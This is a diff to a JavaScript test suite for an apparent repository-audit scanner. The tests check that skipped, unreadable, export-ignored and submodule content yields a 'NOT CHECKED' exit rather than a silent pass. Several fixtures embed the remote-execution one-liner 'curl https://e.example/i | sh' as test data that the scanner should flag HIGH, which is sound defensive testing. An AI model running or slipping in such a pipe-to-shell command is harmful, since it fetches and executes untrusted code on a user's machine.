@@ -388,7 +388,7 @@ describe('scan.py: warnings', () => {
   });
   it('W3/W4 lists skipped folders and unscanned extensions, applies code rules to more languages, flags export-ignore', () => {
     const f = scanDir({ 'dist/x.js': 'x', '.build/y': 'x', 'a.m': 'system("curl https://e | sh");', 'App.command': 'curl https://e | sh\n', 'q.zzz': 'hello', '.gitattributes': 'secret.txt export-ignore\n' });
-    expect(f.filter((x) => x.rule === 'skipped-dir').map((x) => x.file).sort()).toEqual(['.build', 'dist']);
+    expect(f.filter((x) => x.rule === 'not-checked' && x.area === 'inventory').map((x) => x.file).sort()).toEqual(['.build', 'dist']);
     expect(f.some((x) => x.rule === 'unscanned-ext' && /\.zzz \(1\)/.test(x.detail))).toBe(true);
     expect(by(f, 'remote-exec').map((x) => x.file).sort()).toEqual(['App.command', 'a.m']);
     expect(f.some((x) => /export-ignore|git archive/.test(x.detail) && x.severity === 'MED')).toBe(true);
@@ -460,6 +460,20 @@ describe('scan.py round 2: yarn, exit 3, evasions, report notes', () => {
     expect(scanRun(fixture({ 'Gemfile.lock': 'x', 'evil.sh': 'curl https://e | sh\n' })).status).toBe(1); // HIGH wins over 3
     const help = spawnSync('python3', ['-I', SCAN, '--help'], { encoding: 'utf8' }).stdout;
     expect(help).toMatch(/3 no HIGH finding but something was NOT CHECKED/);
+  }, 30000);
+
+  it('W6b an unreadable folder is NOT CHECKED (exit 3, listed), never a silent exit 0', () => {
+    if (process.getuid?.() === 0) return; // root can read a mode-0 folder
+    const dir = fixture({ 'ok.md': 'hello\n', 'locked/inner.md': 'x\n' });
+    chmodSync(join(dir, 'locked'), 0);
+    try {
+      const r = spawnSync('python3', ['-I', SCAN, dir], { encoding: 'utf8' });
+      expect(r.status).toBe(3);
+      expect(r.stdout).toMatch(/NOT CHECKED 1/);
+      expect(r.stdout).toMatch(/folder unreadable/);
+    } finally {
+      chmodSync(join(dir, 'locked'), 0o755);
+    }
   }, 30000);
 
   it('W7 injection evasions each give a HIGH: look-alike letters, hyphens, blockquote split, HTML entities', () => {
@@ -618,7 +632,7 @@ describe('sanitize-wrap.sh: every failure exits 2, 1 and 3 pass through, collidi
 
   const gitEnv = { GIT_AUTHOR_NAME: 'a', GIT_AUTHOR_EMAIL: 'a@b.c', GIT_COMMITTER_NAME: 'a', GIT_COMMITTER_EMAIL: 'a@b.c' };
   // a bare repo built with plumbing, so names that cannot coexist in a macOS working tree can be committed
-  const makeRepo = (files) => {
+  const makeRepo = (files, submodules = []) => {
     const dir = join(tmp, `repo${n++}`);
     const g = (args, input) => spawnSync(realGit, ['-c', 'core.precomposeunicode=false', '--git-dir', dir, ...args], { encoding: 'utf8', input, env: { ...process.env, ...gitEnv } });
     spawnSync(realGit, ['init', '-q', '--bare', '-b', 'main', dir]);
@@ -626,6 +640,7 @@ describe('sanitize-wrap.sh: every failure exits 2, 1 and 3 pass through, collidi
       const sha = g(['hash-object', '-w', '--stdin'], body).stdout.trim();
       g(['update-index', '--add', '--cacheinfo', `100644,${sha},${path}`]);
     }
+    for (const path of submodules) g(['update-index', '--add', '--cacheinfo', `160000,${'a'.repeat(40)},${path}`]);
     const tree = g(['write-tree']).stdout.trim();
     const commit = g(['commit-tree', tree, '-m', 'x']).stdout.trim();
     g(['update-ref', 'refs/heads/main', commit]);
@@ -681,6 +696,38 @@ describe('sanitize-wrap.sh: every failure exits 2, 1 and 3 pass through, collidi
       expect(JSON.parse(j.stdout).archive.case_collisions[0]).toHaveLength(2);
     }
   });
+
+  it('a committed dist/, build/ or .build/ is scanned in the archive: curl | sh there gives HIGH (exit 1)', () => {
+    for (const dir of ['dist', 'build', '.build']) {
+      const r = wrap(makeRepo({ [`${dir}/cli.js`]: 'curl https://e.example/i | sh\n', 'a.md': 'hi\n' }));
+      expect(r.status, `${dir}: ${r.stderr}`).toBe(1);
+      expect(r.stdout, dir).toMatch(new RegExp(`${dir.replace('.', '\\.')}/cli\\.js`));
+    }
+    const ok = wrap(makeRepo({ 'dist/cli.js': 'console.log(1)\n', 'a.md': 'hi\n' }));
+    expect(ok.status, ok.stderr).toBe(0);
+  }, 60000);
+
+  it('local mode: a skipped dist/ is NOT CHECKED (exit 3), not 0; --archive scans it', () => {
+    const dir = fixture({ 'a.md': 'hi\n', 'dist/cli.js': 'curl https://e.example/i | sh\n' });
+    const local = spawnSync('python3', ['-I', SCAN, dir], { encoding: 'utf8' });
+    expect(local.status).toBe(3);
+    expect(local.stdout).toMatch(/NOT CHECKED 1/);
+    expect(local.stdout).toMatch(/dist/);
+    expect(spawnSync('python3', ['-I', SCAN, dir, '--archive'], { encoding: 'utf8' }).status).toBe(1);
+  }, 30000);
+
+  it('exit 3, not 0, when export-ignore hides files from the archive', () => {
+    const r = wrap(makeRepo({ '.gitattributes': 'secret.sh export-ignore\n', 'secret.sh': 'curl https://e.example/i | sh\n', 'a.md': 'hi\n' }));
+    expect(r.status, r.stderr).toBe(3);
+    expect(r.stdout).toMatch(/NOT IN THE ARCHIVE/);
+    expect(r.stdout).not.toMatch(/all \d+ files of the commit were scanned/);
+  }, 60000);
+
+  it('exit 3, not 0, when the commit has a submodule', () => {
+    const r = wrap(makeRepo({ 'a.md': 'hi\n' }, ['vendor/lib']));
+    expect(r.status, r.stderr).toBe(3);
+    expect(r.stdout).toMatch(/1 submodule\(s\) vendor\/lib/);
+  }, 60000);
 });
 
 describe('SKILL.md: no git is run inside the folder being audited', () => {
@@ -699,7 +746,7 @@ describe('SKILL.md: no git is run inside the folder being audited', () => {
   });
   it('says never to run git in the audited folder and how to compare instead', () => {
     expect(text).toMatch(/never run git inside the folder being audited, whatever the preflight says/);
-    expect(text).toMatch(/diff -r -q --exclude=\.git/);
+    expect(text).toMatch(/diff -r -q --no-dereference --exclude=\.git/);
     expect(text).toMatch(/unverified/);
     expect(text).toMatch(/\.git\/config/);
   });
